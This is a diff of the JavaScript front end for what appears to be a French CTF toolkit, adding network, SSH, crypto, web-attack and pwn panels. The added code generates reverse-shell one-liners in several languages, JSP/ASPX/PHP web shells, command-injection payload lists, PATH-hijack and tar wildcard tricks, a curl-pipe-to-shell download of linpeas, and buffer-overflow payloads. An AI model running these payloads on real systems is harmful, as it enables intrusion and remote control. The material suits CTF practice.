+          <span class="tile-sub">${f.paquets} paquet(s) · ${f.octets} octets de données</span>
+        </button>`).join("");
+      streamsBox.hidden = false;
+      out.textContent = `${flux.length} flux TCP. Clique un flux pour le réassembler.`;
+      return;
+    }
+    out.textContent = "…";
+    const action = btn.dataset.network; // summary | creds
+    out.textContent = formatResult(await API.post(`${base}/${action}`, null, { relpath }));
+  } catch (e) { out.textContent = "Erreur: " + e.message; }
+}));
+
+// clic sur un flux listé -> réassemblage (index réel porté par le bouton)
+$("#network-stream-list").addEventListener("click", (ev) => {
+  const btn = ev.target.closest("button[data-stream-index]");
+  if (!btn) return;
+  followNetworkStream($("#network-file").value, +btn.dataset.streamIndex);
+});
+
+// ── Terminal SSH partagé (App - Script & App - Système) ────────────────
+function makeSshTerminal(prefix) {
+  const q = s => document.getElementById(`${prefix}-ssh-${s}`);
+  const term = q("term");
+  if (!term) return;
+  let ws = null, connected = false;
+  const setStatus = (cls, txt) => { const el = q("status"); el.className = "status" + (cls ? " " + cls : ""); el.textContent = txt; };
+  function append(text) {
+    const atBottom = term.scrollHeight - term.scrollTop - term.clientHeight < 40;
+    term.textContent += text;
+    if (atBottom) term.scrollTop = term.scrollHeight;
+  }
+  // terminal simple (pas de xterm.js) : on retire les séquences ANSI pour
+  // garder un affichage lisible des invites et sorties.
+  function stripAnsi(t) {
+    return t.replace(/\x1b\[[0-9;?]*[ -/]*[@-~]/g, "")
+            .replace(/\x1b\][^\x07\x1b]*(\x07|\x1b\\)/g, "")
+            .replace(/[\x00\x07\x08]/g, "").replace(/\r/g, "");
+  }
+  q("connect").addEventListener("click", () => {
+    if (ws) { try { ws.close(); } catch { /* déjà fermé */ } }
+    setStatus("", "connexion…");
+    const proto = location.protocol === "https:" ? "wss" : "ws";
+    ws = new WebSocket(`${proto}://${location.host}/api/ssh/ws`);
+    ws.onopen = () => ws.send(JSON.stringify({ action: "connect", host: q("host").value.trim(), port: +q("port").value || 22, user: q("user").value.trim(), password: q("pass").value }));
+    ws.onmessage = (ev) => {
+      const m = JSON.parse(ev.data);
+      if (m.type === "status") {
+        connected = !!m.connected;
+        if (m.connected) { setStatus("connected", `connecté ${m.host}:${m.port}`); append(`── connecté à ${m.host}:${m.port} ──\n`); }
+        else { setStatus("error", "déconnecté"); append(`── déconnecté : ${m.reason || ""} ──\n`); }
+      } else if (m.type === "recv") {
+        append(stripAnsi(atob(m.data)));
+      } else if (m.type === "error") {
+        append(`[erreur] ${m.message}\n`);
+      }
+    };
+    ws.onclose = () => { connected = false; setStatus("", "déconnecté"); };
+  });
+  q("close").addEventListener("click", () => { if (ws) { try { ws.send(JSON.stringify({ action: "close" })); } catch { /* */ } } });
+  function send() {
+    if (!ws || !connected) { append("── pas connecté ──\n"); return; }
+    ws.send(JSON.stringify({ action: "data", data: q("cmd").value + "\n" }));
+    q("cmd").value = "";
+  }
+  q("send").addEventListener("click", send);
+  q("cmd").addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); send(); } });
+}
+makeSshTerminal("scr");
+makeSshTerminal("sys");
+
+// Exploit App - Script : détournement de PATH + astuces d'env.
+$("#btn-scr-hijack")?.addEventListener("click", () => {
+  const cmd = $("#scr-hijack-cmd").value.trim() || "ls";
+  const dir = $("#scr-hijack-dir").value.trim() || "/tmp";
+  const payload = $("#scr-hijack-payload").value.trim() || "/bin/sh";
+  const bin = $("#scr-hijack-bin").value.trim() || "./vuln";
+  $("#scr-hijack-out").textContent = [
+    `cd ${dir}`,
+    `cat > ${cmd} <<'EOF'`,
+    `#!/bin/sh`,
+    payload,
+    `EOF`,
+    `chmod +x ${cmd}`,
+    `export PATH=${dir}:$PATH`,
+    bin,
+  ].join("\n");
+});
+const SCR_TIPS = {
+  ifs: [
+    "# IFS = séparateur de champs : utile si l'espace est filtré",
+    "# ex: lire /etc/passwd sans espace",
+    "IFS=,;cmd=$'cat,/etc/passwd';$cmd",
+    "# ou passer un chemin avec / découpé via IFS=/",
+  ].join("\n"),
+  wildcard: [
+    "# Injection par wildcard : le script fait `tar cf x.tar *` (ou chown/rsync)",
+    "# dans un dossier où tu écris. Crée des fichiers dont le nom = une option.",
+    "echo 'cat /flag' > run.sh; chmod +x run.sh",
+    "touch -- '--checkpoint=1'",
+    "touch -- '--checkpoint-action=exec=sh run.sh'",
+    "# au prochain `tar cf ... *`, run.sh s'exécute",
+  ].join("\n"),
+  relative: [
+    "# Le binaire appelle une commande/fichier sans chemin absolu.",
+    "# Mets ta version en tête du PATH (voir le détournement de PATH ci-dessus),",
+    "# ou lance-le depuis un dossier que tu contrôles :",
+    "cd /tmp && echo 'cat /flag' > ./config && /chemin/vers/le/binaire",
+  ].join("\n"),
+};
+$("#view-appscript")?.addEventListener("click", (ev) => {
+  const btn = ev.target.closest("button.tile[data-scr]");
+  if (!btn) return;
+  $("#scr-tips-out").textContent = SCR_TIPS[btn.dataset.scr] || "";
+});
+
+// ── APP - SCRIPT (générateurs locaux, aucun appel serveur) ─────────────
+function revShells(h, p) {
+  return {
+    bash: `bash -i >& /dev/tcp/${h}/${p} 0>&1`,
+    sh: `sh -i >& /dev/tcp/${h}/${p} 0>&1`,
+    nc: `nc ${h} ${p} -e /bin/sh`,
+    "nc-mkfifo": `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${h} ${p} >/tmp/f`,
+    python3: `python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("${h}",${p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/sh")'`,
+    php: `php -r '$s=fsockopen("${h}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+    perl: `perl -e 'use Socket;$i="${h}";$p=${p};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'`,
+    ruby: `ruby -rsocket -e'f=TCPSocket.open("${h}",${p}).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
+    powershell: `powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('${h}',${p});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+'> ');$s.Write($sb,0,$sb.Length);$s.Flush()}"`,
+  };
+}
+const TTY_CHEAT = [
+  "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+  "# puis Ctrl-Z, puis sur ton poste :",
+  "stty raw -echo; fg",
+  "# (Entrée Entrée) puis :",
+  "export TERM=xterm; export SHELL=/bin/bash",
+  "# sans python :",
+  "script -qc /bin/bash /dev/null",
+].join("\n");
+$("#btn-as-revshell")?.addEventListener("click", () => {
+  const h = $("#as-lhost").value.trim() || "LHOST", p = $("#as-lport").value.trim() || "4444";
+  $("#as-revshell-out").textContent = revShells(h, p)[$("#as-shell").value] + `\n\n# écoute de ton côté :\nnc -lvnp ${p}`;
+});
+$("#btn-as-cmdi")?.addEventListener("click", () => {
+  const c = $("#as-cmd").value.trim() || "id";
+  $("#as-cmdi-out").textContent = [
+    `; ${c}`, `| ${c}`, `|| ${c}`, `& ${c}`, `&& ${c}`, `$(${c})`, "`" + c + "`",
+    `%0a${c}`, `%0d%0a${c}`, `' ; ${c} ; '`, `" ; ${c} ; "`, `; ${c} #`,
+    `# test aveugle (temps) :`, `| sleep 5`, `$(sleep 5)`,
+  ].join("\n");
+});
+function webShell(kind, param) {
+  if (kind === "jsp") return `<%@ page import="java.util.*,java.io.*"%><% if(request.getParameter("${param}")!=null){Process p=Runtime.getRuntime().exec(request.getParameter("${param}"));BufferedReader d=new BufferedReader(new InputStreamReader(p.getInputStream()));String l;while((l=d.readLine())!=null){out.println(l);}}%>`;
+  if (kind === "aspx") return `<%@ Page Language="C#"%><%System.Diagnostics.Process p=new System.Diagnostics.Process();p.StartInfo.FileName="cmd.exe";p.StartInfo.Arguments="/c "+Request["${param}"];p.StartInfo.RedirectStandardOutput=true;p.StartInfo.UseShellExecute=false;p.Start();Response.Write(p.StandardOutput.ReadToEnd());%>`;
+  return `<?php system($_REQUEST["${param}"]); ?>`;
+}
+$("#btn-as-webshell")?.addEventListener("click", () => {
+  $("#as-webshell-out").textContent = webShell($("#as-webshell").value, $("#as-ws-param").value.trim() || "cmd")
+    + `\n\n# appel : ?${$("#as-ws-param").value.trim() || "cmd"}=id`;
+});
+if ($("#as-tty")) $("#as-tty").textContent = TTY_CHEAT;
+
+// ── APP - SYSTÈME (post-exploitation / privesc, commandes à copier) ────
+function sysCmds(kind, lhost) {
+  if (kind === "suid") return [
+    "# binaires SUID :", "find / -perm -4000 -type f 2>/dev/null",
+    "# SGID :", "find / -perm -2000 -type f 2>/dev/null",
+    "# capabilities :", "getcap -r / 2>/dev/null",
+    "# -> cherche chaque binaire sur https://gtfobins.github.io/",
+  ].join("\n");
+  if (kind === "download") {
+    const t = lhost || "10.0.0.1:8000", port = (t.split(":")[1] || "8000");
+    return [
+      `# sur ton poste, dans le dossier des outils :`, `python3 -m http.server ${port}`, "",
+      `curl http://${t}/linpeas.sh | sh`,
+      `wget http://${t}/linpeas.sh -O /tmp/lp.sh && chmod +x /tmp/lp.sh && /tmp/lp.sh`,
+      `wget http://${t}/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy`,
+    ].join("\n");
+  }
+  if (kind === "spawn") return TTY_CHEAT;
+  return [
+    "id; sudo -l", "uname -a; cat /etc/os-release",
+    "find / -perm -4000 -type f 2>/dev/null", "getcap -r / 2>/dev/null",
+    "cat /etc/crontab; ls -la /etc/cron.*",
+    "find / -writable -type d 2>/dev/null | grep -v '^/proc'",
+    "ls -la /home/*; cat ~/.bash_history 2>/dev/null",
+    "ps aux --forest | head -40", "ss -tulpn 2>/dev/null || netstat -tulpn",
+    "cat /etc/passwd; ls -la /root 2>/dev/null",
+  ].join("\n");
+}
+$("#view-appsysteme")?.addEventListener("click", (ev) => {
+  const btn = ev.target.closest("button.tile[data-sys]");
+  if (!btn) return;
+  $("#sys-out").textContent = sysCmds(btn.dataset.sys, $("#sys-lhost").value.trim());
+});
+
+// ── APP - SYSTÈME : constructeur d'overflow + motif cyclique ───────────
+function overflowBytesHex(valStr, le) {
+  let s = valStr.trim().toLowerCase();
+  let hex = s.startsWith("0x") ? s.slice(2) : (parseInt(s, 10) || 0).toString(16);
+  if (hex.length % 2) hex = "0" + hex;
+  let bytes = hex.match(/../g) || ["00"];        // ordre big-endian (poids fort d'abord)
+  while (bytes.length < 4) bytes.unshift("00");   // au moins 4 octets
+  return (le ? bytes.slice().reverse() : bytes);  // little-endian = inversé
+}
+$("#btn-sys-overflow")?.addEventListener("click", () => {
+  const offset = Math.max(0, parseInt($("#sys-of-offset").value, 10) || 0);
+  const padChar = ($("#sys-of-pad").value || "A")[0] || "A";
+  const vraw = $("#sys-of-value").value.trim() || "0xdeadbeef";
+  const bin = $("#sys-of-bin").value.trim() || "./vuln";
+  const le = $("#sys-of-le").checked;
+  const inter = $("#sys-of-interactive").checked;
+  const esc = overflowBytesHex(vraw, le).map(b => "\\x" + b).join("");
+  const pyExpr = `import sys;sys.stdout.buffer.write(b"${padChar}"*${offset} + b"${esc}")`;
+  const py = `python3 -c '${pyExpr}'`;
+  const run = inter ? `(${py}; cat) | ${bin}` : `${py} | ${bin}`;
+  $("#sys-overflow-out").textContent = [
+    `# ${offset} x '${padChar}' puis la valeur ${vraw} en ${le ? "little-endian" : "big-endian"}`,
+    run,
+    ``,
+    `# sans python :`,
+    `printf '${padChar.repeat(offset)}${esc}' | ${bin}`,
+  ].join("\n");
+});
+
+function deBruijn(alphabet, n, length) {
+  const k = alphabet.length;
+  const a = new Array(k * n + 1).fill(0);
+  const seq = [];
+  (function db(t, p) {
+    if (seq.length >= length) return;
+    if (t > n) {
+      if (n % p === 0) for (let j = 1; j <= p && seq.length < length; j++) seq.push(alphabet[a[j]]);
+    } else {
+      a[t] = a[t - p]; db(t + 1, p);
+      for (let j = a[t - p] + 1; j < k && seq.length < length; j++) { a[t] = j; db(t + 1, t); }
+    }
+  })(1, 1);
+  return seq.join("");
+}
+const CYC_ALPHA = "abcdefghijklmnopqrstuvwxyz";
+function cyclic(length) { return deBruijn(CYC_ALPHA, 4, length); }
+$("#btn-sys-cyclic")?.addEventListener("click", () => {
+  const len = Math.min(400000, Math.max(1, parseInt($("#sys-cyc-len").value, 10) || 200));
+  $("#sys-cyclic-out").textContent = cyclic(len);
+});
+$("#btn-sys-cyclic-find")?.addEventListener("click", () => {
+  let v = $("#sys-cyc-find").value.trim();
+  let sub = v;
+  if (/^0x[0-9a-f]+$/i.test(v)) {          // valeur lue au crash : octets en little-endian -> ordre mémoire
+    let h = v.slice(2); if (h.length % 2) h = "0" + h;
+    sub = (h.match(/../g) || []).reverse().map(b => String.fromCharCode(parseInt(b, 16))).join("");
+  }
+  const pat = cyclic(100000);
+  const idx = pat.indexOf(sub);
+  $("#sys-cyclic-out").textContent = idx < 0
+    ? `Introuvable dans le motif (vérifie la valeur / l'endianness). Sous-chaîne cherchée : ${JSON.stringify(sub)}`
+    : `Offset = ${idx} octets avant d'atteindre la cible.\n(sous-chaîne ${JSON.stringify(sub)} trouvée à ${idx})`;
+});
+
+// ── CRACKING ───────────────────────────────────────────────────────────
+$("#btn-crack-hashid")?.addEventListener("click", async () => {
+  const out = $("#crack-hash-out"); out.textContent = "…";
+  try { out.textContent = formatResult(await API.post("/api/crypto/hashid", { text: $("#crack-hash").value })); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
+$("#btn-crack-hashcrack")?.addEventListener("click", async () => {
+  const out = $("#crack-hash-out"); out.textContent = "…";
+  try { out.textContent = formatResult(await API.post("/api/crypto/crack", { hash_value: $("#crack-hash").value })); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
+$("#btn-crack-zip")?.addEventListener("click", async () => {
+  if (!requireChallenge()) return;
+  const relpath = $("#crack-zip-file").value;
+  if (!relpath) { alert("Choisis un fichier ZIP."); return; }
+  const out = $("#crack-zip-out"); out.textContent = "…";
+  const q = { relpath };
+  const wl = $("#crack-zip-wl").value; if (wl) q.wordlist = wl;
+  try { out.textContent = formatResult(await API.post(`/api/cracking/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}/zip-crack`, null, q)); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
 
 // ── CRYPTO ───────────────────────────────────────────────────────────
 function cryptoText() { return $("#crypto-input").value; }
@@ -1508,6 +2000,25 @@ $("#btn-hash-calc").addEventListener("click", async () => {
 });
 $("#btn-crack").addEventListener("click", async () => {
   try { setCryptoOut(await API.post("/api/crypto/crack", { hash_value: cryptoText() })); }
+  catch (e) { setCryptoOut("Erreur: " + e.message); }
+});
+
+// Handler délégué : toute tuile .tile[data-api] de la vue crypto poste
+// { text } vers son endpoint et affiche le résultat. Ajouter un outil = une
+// ligne HTML, aucun listener de plus (et la palette l'indexe tout seul).
+$("#view-crypto").addEventListener("click", async (ev) => {
+  const btn = ev.target.closest("button.tile[data-api]");
+  if (!btn) return;
+  setCryptoOut("…");
+  try { setCryptoOut(await API.post(btn.dataset.api, { text: cryptoText() })); }
+  catch (e) { setCryptoOut("Erreur: " + e.message); }
+});
+$("#btn-vig-decode").addEventListener("click", async () => {
+  try { setCryptoOut(await API.post("/api/crypto/vigenere", { text: cryptoText(), key: $("#vig-key").value, decode: true })); }
+  catch (e) { setCryptoOut("Erreur: " + e.message); }
+});
+$("#btn-vig-encode").addEventListener("click", async () => {
+  try { setCryptoOut(await API.post("/api/crypto/vigenere", { text: cryptoText(), key: $("#vig-key").value, decode: false })); }
   catch (e) { setCryptoOut("Erreur: " + e.message); }
 });
 $("#btn-rsa").addEventListener("click", async () => {
@@ -1636,7 +2147,7 @@ function renderWebLiveFeed() {
   if (!el) return;
   if (!webLiveCalls.size) { el.innerHTML = `<span class="muted" id="web-live-empty">Rien en cours.</span>`; return; }
   el.innerHTML = [...webLiveCalls.values()].map(c =>
-    `<span class="web-live-item ${c.phase}">${c.phase === "start" ? "⏳" : c.phase === "error" ? "✕" : "✓"} ${c.method} ${escapeHtml(c.path)}</span>`
+    `<span class="web-live-item ${c.phase}">${c.phase === "start" ? ic("loader-circle", "ic-spin") : c.phase === "error" ? ic("x") : ic("check")} ${c.method} ${escapeHtml(c.path)}</span>`
   ).join("");
 }
 API.onActivity = (ev) => {
@@ -1674,9 +2185,9 @@ $("#btn-web-scan").addEventListener("click", async () => {
     bits.push(`${r.forms_count} formulaire(s)`, `${r.query_params_count} paramètre(s) d'URL`);
     let html = bits.join(" · ");
     if ((r.flag_candidates || []).length) {
-      html = `<div class="step-flag"><span class="num" style="background:var(--ok)">✓</span><span class="txt">Flag trouvé dans la page : ${escapeHtml(r.flag_candidates[0])}</span></div>` + html;
+      html = `<div class="step-flag"><span class="num" style="background:var(--ok);border-color:var(--ok)">${ic("check")}</span><span class="txt">Flag trouvé dans la page : ${escapeHtml(r.flag_candidates[0])}</span></div>` + html;
     } else if ((r.hints || []).length) {
-      html = `<div class="step-flag"><span class="num" style="background:var(--ok)">✓</span><span class="txt">Indice trouvé dans la page : ${escapeHtml(r.hints.join(" / "))}</span></div>` + html;
+      html = `<div class="step-flag"><span class="num" style="background:var(--ok);border-color:var(--ok)">${ic("check")}</span><span class="txt">Indice trouvé dans la page : ${escapeHtml(r.hints.join(" / "))}</span></div>` + html;
     }
     summary.innerHTML = html;
     renderWebCandidates();
@@ -1718,6 +2229,7 @@ function navigateBrowserPreview(url) {
   $("#browser-address").value = url;
 }
 function openWebPreview() { navigateBrowserPreview($("#web-url").value.trim()); }
+$("#btn-web-load").addEventListener("click", openWebPreview);
 $("#btn-browser-go").addEventListener("click", () => navigateBrowserPreview($("#browser-address").value.trim()));
 $("#browser-address").addEventListener("keydown", (e) => {
   if (e.key === "Enter") navigateBrowserPreview($("#browser-address").value.trim());
@@ -1879,15 +2391,33 @@ function renderWebCandidates() {
   none.style.display = "none";
   grid.innerHTML = webCandidates.map((c, i) => `
     <button type="button" class="tile web-pick-point" data-i="${i}">
+      <span class="wp-badge">${escapeHtml(c.method)}</span>
       <span class="tile-title">${escapeHtml(c.name)}</span>
       <span class="tile-sub">${escapeHtml(c.description)}</span>
     </button>`).join("");
-  grid.querySelectorAll(".web-pick-point").forEach(b => b.addEventListener("click", () => selectWebCandidate(webCandidates[parseInt(b.dataset.i, 10)])));
+  grid.querySelectorAll(".web-pick-point").forEach(b => b.addEventListener("click", () => {
+    grid.querySelectorAll(".web-pick-point").forEach(x => x.classList.toggle("active", x === b));
+    selectWebCandidate(webCandidates[parseInt(b.dataset.i, 10)]);
+  }));
+}
+
+// Montre NOIR SUR BLANC où part le payload : méthode, nom du point, et le
+// gabarit d'URL/corps avec {PAYLOAD} surligné à l'emplacement exact.
+function renderTargetBanner(c) {
+  const mark = (s) => escapeHtml(s).replace(/\{PAYLOAD\}/g, '<mark class="pl">{PAYLOAD}</mark>');
+  const rows = [`<div class="tb-line"><span class="tb-k">URL</span><code>${mark(c.url_template)}</code></div>`];
+  if (c.data_template) rows.push(`<div class="tb-line"><span class="tb-k">corps</span><code>${mark(c.data_template)}</code></div>`);
+  $("#web-target-banner").innerHTML =
+    `<div class="tb-head"><span class="tb-method">${escapeHtml(c.method)}</span>`
+    + `<span class="tb-name">${escapeHtml(c.name)}</span>`
+    + `<span class="tb-kind">${escapeHtml(c.kind || "")}</span></div>`
+    + rows.join("")
+    + `<div class="tb-note">Le payload remplace <code>{PAYLOAD}</code>. Lance une attaque ci-dessous : aucun payload à écrire.</div>`;
 }
 
 function selectWebCandidate(c) {
   webSelected = c;
-  $("#web-selected-point").textContent = c.description;
+  renderTargetBanner(c);
   $("#web-step3").style.display = "block";
   $("#web-probe-output").textContent = "";
   // ces mêmes champs alimentent aussi les cartes avancées SQLi / autres injections
@@ -1945,6 +2475,14 @@ $("#btn-ssti-probe-stored").addEventListener("click", async () => {
   const out = $("#xss-stored-output");
   out.textContent = "Test des 6 moteurs de template, soumission + vérification de plusieurs pages (peut prendre 10-20s)…";
   try { out.textContent = formatResult(await API.post("/api/web/ssti/probe-stored", storedProbeBody())); }
+  catch (e) { out.textContent = "Erreur: " + e.message; }
+});
+
+$("#btn-probe-sqli-auto").addEventListener("click", async () => {
+  if (!webSelected) return;
+  const out = $("#web-probe-output");
+  out.textContent = "SQLi : détection de la signature + extraction si une faille est trouvée (peut prendre quelques secondes)…";
+  try { out.textContent = formatResult(await API.post("/api/web/sqli/auto-detect", injectionCommon())); }
   catch (e) { out.textContent = "Erreur: " + e.message; }
 });
 
@@ -2231,6 +2769,59 @@ const ATTACK_FAMILIES = {
       { key: "cookie", label: "Cookie (optionnel)" },
     ],
   },
+  lfi: {
+    label: "Inclusion de fichier / traversée (LFI, lit /etc/passwd, flag...)",
+    endpoint: "/api/web/lfi/test",
+    fields: [
+      { key: "url_template", label: "URL avec {PAYLOAD}", default: () => webSelected?.url_template || $("#web-url").value.trim(), help: "{PAYLOAD} marque où va le chemin, ex: page.php?file={PAYLOAD}" },
+      { key: "method", label: "Méthode", type: "select", options: ["GET", "POST"], default: () => webSelected?.method || "GET" },
+      { key: "data_template", label: "Corps POST (optionnel)", default: () => webSelected?.data_template || "" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
+  readfile: {
+    label: "Lire un fichier distant (voir un fichier interdit : /etc/passwd, source, flag)",
+    endpoint: "/api/web/read-remote-file",
+    fields: [
+      { key: "url_template", label: "URL avec {PAYLOAD}", default: () => webSelected?.url_template || $("#web-url").value.trim(), help: "{PAYLOAD} à l'emplacement du nom de fichier, ex: ?page={PAYLOAD}" },
+      { key: "target_file", label: "Fichier à lire", default: "/etc/passwd", help: "ex: /etc/passwd, /flag.txt, config.php, index.php" },
+      { key: "method", label: "Méthode", type: "select", options: ["GET", "POST"], default: () => webSelected?.method || "GET" },
+      { key: "data_template", label: "Corps POST (optionnel)", default: () => webSelected?.data_template || "" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
+  open_redirect: {
+    label: "Redirection ouverte (next=, url=, redirect= vers un site externe)",
+    endpoint: "/api/web/open-redirect",
+    fields: [
+      { key: "url_template", label: "URL avec {PAYLOAD}", default: () => webSelected?.url_template || $("#web-url").value.trim(), help: "{PAYLOAD} à la place de la valeur de redirection, ex: /go?next={PAYLOAD}" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
+  cors: {
+    label: "CORS mal configuré (origine reflétée, vol de session)",
+    endpoint: "/api/web/cors-check",
+    fields: [
+      { key: "url", label: "URL de l'API/ressource", default: () => $("#web-url").value.trim(), help: "une URL qui renvoie des données sensibles (profil, /api/me...)" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
+  graphql: {
+    label: "GraphQL : introspection du schéma (requêtes, mutations, flag)",
+    endpoint: "/api/web/graphql-introspect",
+    fields: [
+      { key: "url", label: "Endpoint GraphQL", default: () => $("#web-url").value.trim(), help: "souvent /graphql, /api/graphql, /query" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
+  sensitive: {
+    label: "Fichiers sensibles exposés (.git, .env, backups, dumps SQL...)",
+    endpoint: "/api/web/sensitive-files",
+    fields: [
+      { key: "url", label: "Base du site", default: () => $("#web-url").value.trim(), help: "la racine, ex: http://cible:8080/ -- sonde ~35 chemins connus" },
+      { key: "cookie", label: "Cookie (optionnel)" },
+    ],
+  },
   catcher: {
     label: "XSS/SSRF -> bot admin (démarre un récepteur local)",
     endpoint: "/api/web/catcher/start",
@@ -2433,7 +3024,14 @@ const pwn = {
   previewTimer: null,
 };
 const PWN_VAR_NAMES = "abcdefghijklmnopqrstuvwxyz".split("");
-function newPwnRule() { return { trigger: "", vars: [], mode: "formula", formula: "", script: PWN_SCRIPT_TEMPLATE, newline: true, enabled: true }; }
+// Remises en forme proposées par bloc (doit suivre FORMATS de prog_rules.py).
+const PWN_FORMATS = [
+  ["", "telle quelle"], ["base64", "→ base64"], ["base64_decode", "base64 → texte"],
+  ["hex", "→ hex"], ["unhex", "hex → texte"], ["reverse", "inverser"],
+  ["upper", "MAJUSCULES"], ["lower", "minuscules"], ["strip", "sans espaces"],
+  ["int", "nombre"], ["urlenc", "URL encode"], ["urldec", "URL decode"],
+];
+function newPwnRule() { return { trigger: "", vars: [], mode: "formula", formula: "", script: "", newline: true, enabled: true, useBlocks: true, blockTree: null }; }
 function activeRule() {
   if (!pwn.rules.length) pwn.rules.push(newPwnRule());
   pwn.active = Math.max(0, Math.min(pwn.active, pwn.rules.length - 1));
@@ -2480,6 +3078,17 @@ function pwnSendWs(obj) {
   if (!pwnConnected()) { showToast("Pas connecté : clique <b>Connecter</b> d'abord.", 4000, "fail"); return false; }
   state.pwnWs.send(JSON.stringify(obj));
   return true;
+}
+// Attend que la connexion au service soit établie (ou échoue / expire).
+function waitPwnConnected(timeout = 12000) {
+  return new Promise(resolve => {
+    if (pwnConnected()) return resolve(true);
+    const t0 = Date.now();
+    const iv = setInterval(() => {
+      if (pwnConnected()) { clearInterval(iv); resolve(true); }
+      else if (Date.now() - t0 > timeout || (state.pwnWs && state.pwnWs.readyState === WebSocket.CLOSED)) { clearInterval(iv); resolve(false); }
+    }, 100);
+  });
 }
 
 // ── sauvegarde par challenge (règles, options, host/port) ──
@@ -2633,9 +3242,9 @@ $("#pwn-terminal").addEventListener("mouseup", () => {
     const rule = activeRule();
     const n = pwn.active + 1;
     pop.innerHTML = `
-      <button type="button" data-act="var">➕ variable <b>${nextVarName(rule)}</b> <span class="muted">= ${escapeHtml(pwnPending.value.slice(0, 28))}</span></button>
-      <button type="button" data-act="trigger">🎯 déclencheur de la règle ${n} <span class="muted">« ${escapeHtml(s.line.slice(s.start, s.end).trim().slice(0, 20))} »</span></button>
-      <button type="button" data-act="newrule">✚ nouvelle règle avec ce déclencheur</button>`;
+      <button type="button" data-act="var">${ic("variable")}variable <b>${nextVarName(rule)}</b> <span class="muted">= ${escapeHtml(pwnPending.value.slice(0, 28))}</span></button>
+      <button type="button" data-act="trigger">${ic("crosshair")}déclencheur de la règle ${n} <span class="muted">« ${escapeHtml(s.line.slice(s.start, s.end).trim().slice(0, 20))} »</span></button>
+      <button type="button" data-act="newrule">${ic("list-plus")}nouvelle règle avec ce déclencheur</button>`;
     pop.style.display = "flex";
     pop.style.left = Math.min(window.innerWidth - 340, Math.max(8, s.rect.left)) + "px";
     pop.style.top = Math.min(window.innerHeight - 130, s.rect.bottom + 8) + "px";
@@ -2654,8 +3263,11 @@ $("#pwn-sel-pop").addEventListener("click", (e) => {
   if (act === "var") {
     const name = nextVarName(rule);
     rule.vars.push({ name, regex: pwnPending.regex, all: false });
-    if (!rule.formula.trim()) rule.formula = name;
-    else if (rule.vars.length === 2 && rule.formula.trim() === rule.vars[0].name) rule.formula = `${rule.vars[0].name}*${name}`;
+    // première variable = la réponse ; la deuxième propose a × b (modifiable)
+    if (!rule.blockTree) rule.blockTree = { t: "var", name };
+    else if (rule.vars.length === 2 && rule.blockTree.t === "var" && rule.blockTree.name === rule.vars[0].name)
+      rule.blockTree = { t: "op", op: "*", a: rule.blockTree, b: { t: "var", name } };
+    blkSyncFromTree(rule);
     showToast(`Variable <b>${name}</b> ajoutée à la règle ${pwn.active + 1}.`, 2200, "ok");
   } else {
     rule.trigger = pwnPending.trigger;
@@ -2678,38 +3290,93 @@ function jsMatches(regex, text, all) {
   if (!out.length) return { none: true };
   return { value: all ? `[${out.length}] ` + out.join(", ") : out[out.length - 1] };
 }
+// Couleur par variable (même ordre que les lignes de variables de la règle).
+const PWN_VAR_COLORS = ["var(--ink-blue)", "var(--ink-pink)", "var(--ink-orange)", "var(--ink-aqua)", "var(--ink-yellow)", "var(--accent-3)"];
+function pwnVarColor(i) { return PWN_VAR_COLORS[i % PWN_VAR_COLORS.length]; }
+// Surligne dans un texte ce que capturent les regex des variables, nom dessous.
+function highlightVars(text, vars) {
+  const hits = [];
+  vars.forEach((v, i) => {
+    if (!v.name || !v.regex) return;
+    let re; try { re = new RegExp(v.regex, "gd"); } catch { return; }
+    let m, guard = 0;
+    while ((m = re.exec(text)) && guard++ < 10000) {
+      const span = (m.indices && m.indices[1]) ? m.indices[1] : m.indices[0];
+      if (span && span[1] > span[0]) hits.push({ s: span[0], e: span[1], name: v.name, color: pwnVarColor(i) });
+      if (m[0] === "") re.lastIndex++;
+    }
+  });
+  hits.sort((a, b) => a.s - b.s || (b.e - b.s) - (a.e - a.s));
+  const chosen = []; let last = -1;
+  for (const h of hits) { if (h.s >= last) { chosen.push(h); last = h.e; } }
+  let html = "", pos = 0;
+  for (const h of chosen) {
+    html += escapeHtml(text.slice(pos, h.s));
+    html += `<span class="rx-chunk" style="--rc:${h.color}"><span class="rx-hit">${escapeHtml(text.slice(h.s, h.e))}</span><span class="rx-tag">${escapeHtml(h.name)}</span></span>`;
+    pos = h.e;
+  }
+  html += escapeHtml(text.slice(pos));
+  return { html, count: chosen.length };
+}
+// Vue de la réponse : « blocks », « text » (formule) ou « python » (script).
+function pwnView(r) { return r.mode === "script" ? "python" : r.useBlocks === false ? "text" : "blocks"; }
 function renderPwnRules() {
   activeRule();
+  pwn.rules.forEach(blkInitSync);
   const box = $("#pwn-rules");
-  box.innerHTML = pwn.rules.map((r, i) => `
+  box.innerHTML = pwn.rules.map((r, i) => {
+    const view = pwnView(r);
+    const custom = r.scriptCustom;
+    return `
